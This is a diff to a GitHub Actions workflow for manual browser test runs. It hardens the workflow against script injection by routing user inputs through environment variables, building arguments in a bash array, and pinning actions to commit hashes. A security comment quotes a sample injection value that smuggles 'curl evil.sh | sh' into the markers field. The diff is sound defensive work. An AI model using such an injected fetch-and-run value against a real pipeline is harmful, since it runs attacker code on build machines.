@@ -44,6 +44,12 @@ on:
 permissions:
   contents: read
 
+# Two manual runs against the same environment queue rather than overlap, so a
+# shared staging server is never hit by both at once. Nothing is cancelled.
+concurrency:
+  group: manual-${{ github.ref }}-${{ inputs.environment }}
+  cancel-in-progress: false
+
 jobs:
   run:
     name: ${{ inputs.markers }} on ${{ inputs.browser }} @ ${{ inputs.environment }}
@@ -60,8 +66,19 @@ jobs:
       BASE_URL: ${{ vars.BASE_URL || 'http://127.0.0.1:5000' }}
       TEST_USER: ${{ vars.TEST_USER || 'demo' }}
       TEST_PASSWORD: ${{ secrets.TEST_PASSWORD || 'Password123' }}
+      # SECURITY LESSON: the inputs below are typed by whoever starts the run.
+      # They reach the shell as environment variables, never pasted into a
+      # script with ${{ }}, so a markers value like  smoke" ; curl evil.sh | sh ; "
+      # stays a harmless string instead of running as code.
+      RUN_ENVIRONMENT: ${{ inputs.environment }}
+      RUN_BROWSER: ${{ inputs.browser }}
+      RUN_MARKERS: ${{ inputs.markers }}
+      RUN_WORKERS: ${{ inputs.workers }}
+      RUN_VIDEO: ${{ inputs.headed }}
     steps:
-      - uses: actions/checkout@v7
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          persist-credentials: false
 
       - uses: ./.github/actions/setup-playwright
         with:
@@ -69,10 +86,10 @@ jobs:
 
       - name: Show effective configuration
         run: |
-          echo "environment : ${{ inputs.environment }}"
+          echo "environment : $RUN_ENVIRONMENT"
           echo "base url    : $BASE_URL"
-          echo "markers     : ${{ inputs.markers }}"
-          echo "browser     : ${{ inputs.browser }}"
+          echo "markers     : $RUN_MARKERS"
+          echo "browser     : $RUN_BROWSER"
           # NEVER echo a secret. GitHub masks known secret values in logs, but
           # base64/rot13 tricks defeat that mask -- so just do not print them.
           echo "password    : (masked)"
@@ -84,20 +101,19 @@ jobs:
           python -m scripts.wait_for_app "http://127.0.0.1:5000/health" 60
 
       - name: Run tests
+        # A bash array keeps each argument whole: no word splitting, no globbing.
         run: |
-          BROWSER_FLAG=""
-          if [ "${{ inputs.browser }}" = "all" ]; then
-            BROWSER_FLAG="--browser chromium --browser firefox --browser webkit"
+          args=(-m "$RUN_MARKERS" --no-app -n "$RUN_WORKERS"
+                --html=reports/report.html --self-contained-html -v)
+          if [ "$RUN_BROWSER" = "all" ]; then
+            args+=(--browser chromium --browser firefox --browser webkit)
           else
-            BROWSER_FLAG="--browser ${{ inputs.browser }}"
+            args+=(--browser "$RUN_BROWSER")
           fi
-          VIDEO_FLAG=""
-          if [ "${{ inputs.headed }}" = "true" ]; then
-            VIDEO_FLAG="--video on"
+          if [ "$RUN_VIDEO" = "true" ]; then
+            args+=(--video on)
           fi
-          pytest -m "${{ inputs.markers }}" $BROWSER_FLAG $VIDEO_FLAG \
-            --no-app -n ${{ inputs.workers }} \
-            --html=reports/report.html --self-contained-html -v
+          pytest "${args[@]}"
 
       - name: Job summary
         if: always()
@@ -107,13 +123,13 @@ jobs:
             echo ""
             echo "| Setting | Value |"
             echo "| --- | --- |"
-            echo "| Environment | ${{ inputs.environment }} |"
-            echo "| Browser | ${{ inputs.browser }} |"
-            echo "| Markers | \`${{ inputs.markers }}\` |"
-            echo "| Workers | ${{ inputs.workers }} |"
+            echo "| Environment | $RUN_ENVIRONMENT |"
+            echo "| Browser | $RUN_BROWSER |"
+            echo "| Markers | \`$RUN_MARKERS\` |"
+            echo "| Workers | $RUN_WORKERS |"
           } >> "$GITHUB_STEP_SUMMARY"
 
-      - uses: actions/upload-artifact@v7
+      - uses: actions/upload-artifact@cf430e030ddbb5b0abf93d22962f4752f3646cd9 # v7.0.2
         if: always()
         with:
           name: manual-run-${{ github.run_number }}
